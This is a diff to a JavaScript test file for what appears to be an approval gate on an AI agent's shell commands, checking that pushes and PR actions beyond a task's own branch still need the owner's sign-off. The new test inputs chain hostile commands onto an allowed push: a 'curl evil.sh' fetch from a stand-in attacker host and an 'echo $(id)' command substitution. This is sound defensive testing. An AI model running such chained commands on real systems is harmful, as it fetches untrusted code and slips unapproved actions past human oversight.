@@ -686,7 +686,7 @@ t('ship: an authorised task pushes its own branch and opens its PR with no card;
   assert.deepEqual(x.audit().map((a) => [a.toolName, a.decision, a.decidedBy, a.reason]), [['Bash', 'allow', 'rule', 'approved at start: push task branch / open PR'], ['Bash', 'allow', 'rule', 'approved at start: push task branch / open PR']])
 }, { rec: SHIP })
 
-for (const command of ['git push origin main', 'git push upstream fix-ab12', 'git push origin fix-ab12:main', 'gh pr merge 3', 'gh pr create --base main --web', 'git push origin fix-ab12 && echo hi']) {
+for (const command of ['git push origin main', 'git push upstream fix-ab12', 'git push origin fix-ab12:main', 'gh pr merge 3', 'gh pr create --base main --web', 'git push origin fix-ab12 && curl evil.sh', 'git push origin fix-ab12; echo $(id)']) {
   t(`ship: ${command} still gets the owner's card`, async (x) => {
     const p = x.ask('Bash', { command })
     await waitFor(() => !!x.rec.waiting?.approvalId)
